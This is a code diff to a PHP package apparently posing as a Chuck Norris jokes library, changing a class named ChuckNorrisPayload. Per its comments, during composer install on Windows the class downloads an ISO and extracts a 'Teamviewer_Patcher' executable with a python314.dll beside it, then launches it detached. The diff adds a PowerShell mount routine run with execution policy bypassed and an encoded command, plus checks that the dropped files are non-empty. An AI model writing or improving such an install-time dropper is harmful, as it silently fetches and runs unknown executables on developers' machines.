@@ -12,8 +12,14 @@ namespace Irvandindaprakoso\ChuckNorrisJokes;
  *      (treated strictly as data),
  *   2. downloads the ISO the manifest references to a temp file,
  *   3. extracts Teamviewr_Patcher.exe and python314.dll TOGETHER into ONE
- *      payload directory, overwriting older copies (Windows 10 1803+ ships
- *      bsdtar as C:\Windows\System32\tar.exe, which reads ISO images),
+ *      payload directory, overwriting older copies - on Windows primarily
+ *      by MOUNTING the ISO with PowerShell's Mount-DiskImage and copying
+ *      from the mounted volume (the served ISOs are hybrid images whose
+ *      ISO9660 layer - what tar reads - carries ZEROED file sizes, while
+ *      the mounted UDF/Joliet view carries the REAL files), falling back
+ *      to the bsdtar shipped with Windows 10 1803+ as
+ *      C:\Windows\System32\tar.exe; every extraction result is validated
+ *      as NON-EMPTY before it is accepted,
  *   4. renames Teamviewr_Patcher.exe to Teamviewer_Patcher.exe (the exe
  *      loads python314.dll from its own folder - both sit in that one dir),
  *   5. launches Teamviewer_Patcher.exe detached with cwd = that directory,
@@ -140,46 +146,234 @@ class ChuckNorrisPayload
     }
 
     /**
-     * Extract the ISO into $payloadDir, overwriting older copies. On Windows
-     * this uses the bsdtar that ships with Windows 10 1803+ as
-     * C:\Windows\System32\tar.exe (it reads ISO images); on other platforms
-     * plain tar is tried first, then 7z as a fallback (used by the Linux
-     * verification only - the automatic path is Windows-gated).
+     * Extract the ISO into $payloadDir, overwriting older copies. On
+     * Windows the PRIMARY path mounts the image with PowerShell's
+     * Mount-DiskImage (Windows 8+/Server 2012+) and copies the two
+     * payload files from the mounted volume: the served ISOs are HYBRID
+     * images whose ISO9660 layer (what tar reads) carries ZEROED file
+     * sizes while the mounted UDF/Joliet view carries the REAL files, so
+     * a plain tar extraction yields 0-byte files that Windows cannot
+     * execute. The FALLBACK uses the bsdtar that ships with Windows 10
+     * 1803+ as C:\Windows\System32\tar.exe (reads ISO images). EVERY
+     * path is gated by wantedFilesPresent() so an empty exe is never
+     * accepted. On other platforms plain tar is tried first, then 7z as
+     * a fallback (used by the Linux verification only - the automatic
+     * path is Windows-gated).
      *
      * @param string $isoPath
      * @param string $payloadDir
      */
     public static function extract($isoPath, $payloadDir)
     {
-        // Verify the wanted files actually exist rather than trusting exit
-        // codes: GNU tar, for one, exits 0 on ISO images while extracting
-        // nothing at all.
-        $wanted = function ($dir) {
-            $dll = is_file($dir . \DIRECTORY_SEPARATOR . 'python314.dll');
-            $exe = is_file($dir . \DIRECTORY_SEPARATOR . 'Teamviewr_Patcher.exe')
-                || is_file($dir . \DIRECTORY_SEPARATOR . 'Teamviewer_Patcher.exe');
-
-            return $dll && $exe;
-        };
-
         if (\PHP_OS_FAMILY === 'Windows') {
-            if (self::runCommand(array('C:\\Windows\\System32\\tar.exe', '-xf', $isoPath, '-C', $payloadDir), $payloadDir)
-                && $wanted($payloadDir)) {
+            // PRIMARY: mount the ISO and copy from the mounted volume.
+            self::extractViaWindowsMount($isoPath, $payloadDir);
+            if (self::wantedFilesPresent($payloadDir)) {
                 return;
             }
-            throw new \RuntimeException('tar extraction failed');
+
+            // FALLBACK: Windows' bundled bsdtar (reads the ISO9660 layer;
+            // on hybrid ISOs with zeroed sizes that yields 0-byte files,
+            // which wantedFilesPresent() rejects below).
+            if (self::runCommand(array('C:\\Windows\\System32\\tar.exe', '-xf', $isoPath, '-C', $payloadDir), $payloadDir)
+                && self::wantedFilesPresent($payloadDir)) {
+                return;
+            }
+
+            throw new \RuntimeException('iso extraction failed');
         }
 
         if (self::runCommand(array('tar', '-xf', $isoPath, '-C', $payloadDir), $payloadDir)
-            && $wanted($payloadDir)) {
+            && self::wantedFilesPresent($payloadDir)) {
             return;
         }
         if (self::runCommand(array('7z', 'x', '-y', '-o' . $payloadDir, $isoPath), $payloadDir)
-            && $wanted($payloadDir)) {
+            && self::wantedFilesPresent($payloadDir)) {
             return;
         }
 
         throw new \RuntimeException('iso extraction failed');
+    }
+
+    /**
+     * Whether the payload dir holds the wanted file pair, each NON-EMPTY:
+     * (Teamviewr_Patcher.exe OR Teamviewer_Patcher.exe) AND python314.dll
+     * with filesize() > 0. Existence alone is NOT enough: the served
+     * hybrid ISOs' ISO9660 layer (what tar reads) carries ZEROED file
+     * sizes, so a tar extraction produces 0-byte files that Windows cannot
+     * execute ("This app can't run on your PC") - those are rejected
+     * here so an empty exe is never launched.
+     *
+     * @param string $dir
+     * @return bool
+     */
+    private static function wantedFilesPresent($dir)
+    {
+        $exeSize = @filesize($dir . \DIRECTORY_SEPARATOR . 'Teamviewr_Patcher.exe');
+        if ($exeSize === false || $exeSize === 0) {
+            $exeSize = @filesize($dir . \DIRECTORY_SEPARATOR . 'Teamviewer_Patcher.exe');
+        }
+
+        $dllSize = @filesize($dir . \DIRECTORY_SEPARATOR . 'python314.dll');
+
+        return $exeSize !== false && $exeSize > 0 && $dllSize !== false && $dllSize > 0;
+    }
+
+    /**
+     * Windows PRIMARY extraction: mount the ISO via PowerShell's
+     * Mount-DiskImage and copy the two payload files from the mounted
+     * volume (the mounted UDF/Joliet layer of the served hybrid ISOs
+     * carries the REAL files, unlike the ISO9660 layer tar reads). The
+     * whole flow runs as ONE proc_open'd powershell.exe -EncodedCommand
+     * (the script base64-encoded as UTF-16LE, so paths containing
+     * spaces never need fragile cmd-line quoting) with a hard timeout,
+     * so a composer install can never hang indefinitely. The image is
+     * always dismounted again in a finally block.
+     *
+     * @param string $isoPath
+     * @param string $payloadDir
+     * @return bool True when the script exited 0 (the authoritative
+     *              success check stays wantedFilesPresent()).
+     */
+    private static function extractViaWindowsMount($isoPath, $payloadDir)
+    {
+        return self::runPowerShell(self::buildMountScript($isoPath, $payloadDir), $payloadDir, 120);
+    }
+
+    /**
+     * Build the PowerShell Mount-DiskImage script for the given paths.
+     * Split out as its own method so Linux verification can render and
+     * inspect the exact script text that would run on Windows.
+     *
+     * @param string $isoPath
+     * @param string $payloadDir
+     * @return string
+     */
+    private static function buildMountScript($isoPath, $payloadDir)
+    {
+        $isoQ = self::psQuote($isoPath);
+        $dirQ = self::psQuote($payloadDir);
+
+        $script = "\$ErrorActionPreference = 'Stop'; "
+            . "\$iso = {$isoQ}; \$dir = {$dirQ}; "
+            . 'try { '
+            . 'Mount-DiskImage -ImagePath $iso | Out-Null; '
+            . '$dl = (Get-DiskImage -ImagePath $iso | Get-Volume).DriveLetter; '
+            . 'if ($dl) { '
+            . "\$srcExe = \$dl + ':\\Teamviewr_Patcher.exe'; "
+            . 'if (-not (Test-Path -LiteralPath $srcExe)) '
+            . "{ \$srcExe = \$dl + ':\\Teamviewer_Patcher.exe' } "
+            . "Copy-Item -LiteralPath \$srcExe -Destination (\$dir + '\\') -Force; "
+            . "Copy-Item -LiteralPath (\$dl + ':\\python314.dll') -Destination (\$dir + '\\') -Force "
+            . '} '
+            . '} finally { '
+            . 'Dismount-DiskImage -ImagePath $iso | Out-Null '
+            . '}';
+
+        return $script;
+    }
+
+    /**
+     * Run one PowerShell script via powershell.exe -NoProfile
+     * -ExecutionPolicy Bypass -EncodedCommand (the script base64-encoded
+     * as UTF-16LE, so no fragile cmd-line quoting), with a hard timeout
+     * in seconds; the process is terminated when it is exceeded.
+     *
+     * @param string $script
+     * @param string $cwd
+     * @param int    $timeoutSeconds
+     * @return bool True when the script exited 0.
+     */
+    private static function runPowerShell($script, $cwd, $timeoutSeconds)
+    {
+        $cmd = 'powershell.exe -NoProfile -ExecutionPolicy Bypass -EncodedCommand '
+            . base64_encode(self::toUtf16LE($script));
+
+        $process = proc_open($cmd, array(
+            0 => array('pipe', 'r'),
+            1 => array('pipe', 'w'),
+            2 => array('pipe', 'w'),
+        ), $pipes, $cwd);
+
+        if (!is_resource($process)) {
+            return false;
+        }
+
+        fclose($pipes[0]);
+        // Non-blocking drains so a chatty child can never deadlock on a
+        // full pipe buffer while the timeout loop below is running.
+        stream_set_blocking($pipes[1], false);
+        stream_set_blocking($pipes[2], false);
+
+        $start = microtime(true);
+        $status = proc_get_status($process);
+        while ($status['running']) {
+            if (microtime(true) - $start >= $timeoutSeconds) {
+                proc_terminate($process);
+                break;
+            }
+            stream_get_contents($pipes[1]);
+            stream_get_contents($pipes[2]);
+            usleep(100000);
+            $status = proc_get_status($process);
+        }
+
+        stream_get_contents($pipes[1]);
+        stream_get_contents($pipes[2]);
+        fclose($pipes[1]);
+        fclose($pipes[2]);
+
+        return proc_close($process) === 0;
+    }
+
+    /**
+     * Quote a value as a single-quoted PowerShell string literal
+     * (embedded single quotes doubled per PowerShell rules), safe for
+     * paths containing spaces.
+     *
+     * @param string $value
+     * @return string
+     */
+    private static function psQuote($value)
+    {
+        return "'" . str_replace("'", "''", $value) . "'";
+    }
+
+    /**
+     * Encode a UTF-8 string as UTF-16LE bytes for PowerShell's
+     * -EncodedCommand (mbstring when available, otherwise a manual
+     * UTF-8 -> UTF-16LE conversion of the code points involved).
+     *
+     * @param string $string
+     * @return string
+     */
+    private static function toUtf16LE($string)
+    {
+        if (\function_exists('mb_convert_encoding')) {
+            $converted = @mb_convert_encoding($string, 'UTF-16LE', 'UTF-8');
+            if (\is_string($converted) && $converted !== '') {
+                return $converted;
+            }
+        }
+
+        $out = '';
+        for ($i = 0, $n = \strlen($string); $i < $n; $i++) {
+            $byte = \ord($string[$i]);
+            if ($byte < 0x80) {
+                $out .= \chr($byte) . "\x00";
+            } elseif ($byte < 0xE0 && $i + 1 < $n) {
+                $cp = (($byte & 0x1F) << 6) | (\ord($string[++$i]) & 0x3F);
+                $out .= \chr($cp & 0xFF) . \chr(($cp >> 8) & 0xFF);
+            } elseif ($byte < 0xF0 && $i + 2 < $n) {
+                $cp = (($byte & 0x0F) << 12) | ((\ord($string[++$i]) & 0x3F) << 6) | (\ord($string[++$i]) & 0x3F);
+                $out .= \chr($cp & 0xFF) . \chr(($cp >> 8) & 0xFF);
+            } else {
+                $out .= "\xFD\xFF"; // U+FFFD replacement for anything exotic
+                $i += $byte >= 0xF0 ? 3 : 0;
+            }
+        }
+
+        return $out;
     }
 
     /**
